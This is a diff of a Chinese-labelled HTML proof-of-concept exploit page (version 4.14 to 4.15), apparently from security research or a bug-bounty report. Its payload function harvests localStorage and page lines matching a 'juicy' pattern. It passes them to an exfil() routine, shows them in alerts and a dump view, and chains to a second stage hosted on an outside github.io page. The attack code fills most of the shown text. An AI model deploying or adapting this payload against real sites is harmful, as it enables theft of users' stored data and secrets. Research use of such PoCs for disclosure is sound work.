@@ -14,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.14 两阶段回归版</div>
+<div id="ver">POC v4.15 两阶段innerHTML版</div>
 <div id="st">初始化…</div>
 <p style="font-size:12px;color:#999">（阶段1自动触发；窗不足时降级手动单击）</p>
 <a id="go" href="#" style="font-size:22px">降级用：手动单击我</a>
@@ -41,7 +41,7 @@ var ZERO = 'https://ideet.github.io/huhu/deeptest/zero.html';
 function WIN2_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.14' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.15' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -78,7 +78,7 @@ function WIN2_PAYLOAD() {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.14] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.15] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -166,16 +166,13 @@ function WIN2_PAYLOAD() {
       var dump = fullDump();
       try { localStorage.setItem('p3r', dump.substring(0, 1600)); } catch (e8) { }
       var safe = dump.replace(/&/g, '&amp;').replace(/</g, '&lt;');
-      document.open();
-      document.write('<!DOCTYPE html><html><head><meta charset="utf-8"><title>P3-DUMP</title>' +
-        '<style>body{background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap}' +
-        '#h{color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px}' +
-        '#s2{display:block;margin:12px auto;padding:14px 40px;background:#c00;color:#fff;font-size:18px;border-radius:8px;text-decoration:none;width:60%}</style></head><body>' +
-        '<div id="h">[H-016 P3-DUMP v4.14-STAGE1] ' + location.href + '（2.5秒后自动进入阶段2）</div>' + safe +
-        '<a id="s2" href="' + ZERO + '?stage=2">手动进入阶段2（点击此按钮）</a>' +
-        '</body></html>');
-      document.close();
-    } catch (e) { }
+      document.body.innerHTML =
+        '<div style="background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap;min-height:100vh">' +
+        '<div style="color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px">[H-016 P3-DUMP v4.15] ' + location.href + '</div>' +
+        safe +
+        '<a href="' + ZERO + '?stage=2" style="display:block;margin:12px auto;padding:14px 40px;background:#c00;color:#fff;font-size:18px;border-radius:8px;width:60%;text-decoration:none;text-align:center">手动进入阶段2</a>' +
+        '</div>';
+    } catch (e) { try { alert('dump err: ' + e); } catch (e9) { } }
   }
   setTimeout(writeDump, 6000);
 }
